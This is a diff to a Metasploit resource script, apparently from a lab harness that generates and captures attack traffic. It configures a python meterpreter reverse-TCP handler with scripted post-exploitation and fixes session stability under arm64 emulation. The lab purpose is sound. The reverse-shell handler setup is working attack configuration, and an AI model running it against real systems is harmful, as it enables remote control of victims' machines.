@@ -17,10 +17,25 @@ set PAYLOAD python/meterpreter/reverse_tcp
 set LHOST generator
 set LPORT 4444
 set ExitOnSession false
-set AutoRunScript multi_console_command -rc /lab/operator_session.rc
+# python/meterpreter forks by default: the stage backgrounds itself, the stager process exits, and
+# under emulation (arm64) the backgrounded child's socket hand-off is unreliable, so the handler
+# sees the connection drop the instant the stage lands ("session closed, Reason: Died") before the
+# session ever opens. Keep the session in the foreground stager process instead.
+set MeterpreterTryToFork false
+# Under emulation the python meterpreter answers the post-stage keepalive slowly; the default
+# auto-verify can reap the session as dead before it settles. The scripted sequence is the real
+# liveness proof, so skip the probe.
+set AutoVerifySession false
+# multi_console_command takes -r <file> (one command per line; it skips blank and # lines itself),
+# not -rc: with the wrong flag its command list is nil and the AutoRunScript dies with
+# "NoMethodError undefined method 'split' for nil", so the scripted post-exploitation never runs.
+set AutoRunScript multi_console_command -r /lab/operator_session.rc
 exploit -j -z
 
 # Give the victim time to connect and the session script to finish, then stop. CYBERLAB_TIMEOUT
 # bounds the whole run; the generator must exit so 'cyberlab run' proceeds to teardown and capture.
-sleep 45
+# The window is generous because under emulation (arm64) the stage transfer, the TLV session and
+# the scripted post-exploitation sequence all run far slower than on native amd64; it must outlast
+# the victim's connect-retry window above plus the whole session, or the capture truncates.
+sleep 180
 exit -y
